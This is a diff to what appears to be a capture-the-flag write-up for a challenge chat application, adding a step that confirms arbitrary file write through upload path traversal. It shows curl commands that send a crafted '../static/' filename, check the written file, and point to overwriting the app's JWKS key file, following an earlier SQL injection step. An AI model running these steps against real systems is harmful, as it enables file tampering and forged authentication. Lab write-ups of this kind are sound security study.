@@ -141,3 +141,35 @@ export ADMIN_ID="a9ed9e91-fe20-4b7f-bd45-9e37a6f05aee"
 
 > **Instance note:** The administrator username and UUID are generated at application startup. They may be different when a new challenge instance is launched. Re-run the SQL injection and use the ID returned by that instance.
 
+
+## 4. Confirm arbitrary file write with upload path traversal
+
+The application stored uploaded files using the client-supplied filename. A harmless probe confirmed that `../` components were not removed:
+
+```bash
+echo "BISTRO_UPLOAD_TEST" > /tmp/bistro-probe.txt
+
+curl -sS -i -b /tmp/bobby.cookies \
+  -F 'message=upload test' \
+  -F 'attachment=@/tmp/bistro-probe.txt;filename=../static/bistro-probe.txt' \
+  "$BASE/api/chat-messages"
+```
+
+The uploaded file was then accessible from the static directory:
+
+```bash
+curl -i "$BASE/static/bistro-probe.txt"
+```
+
+The response contained:
+
+```text
+BISTRO_UPLOAD_TEST
+```
+
+This confirmed that the upload path could escape the uploads directory. The same issue could be used to overwrite the application's static JWKS file at:
+
+```text
+static/.well-known/jwks.json
+```
+
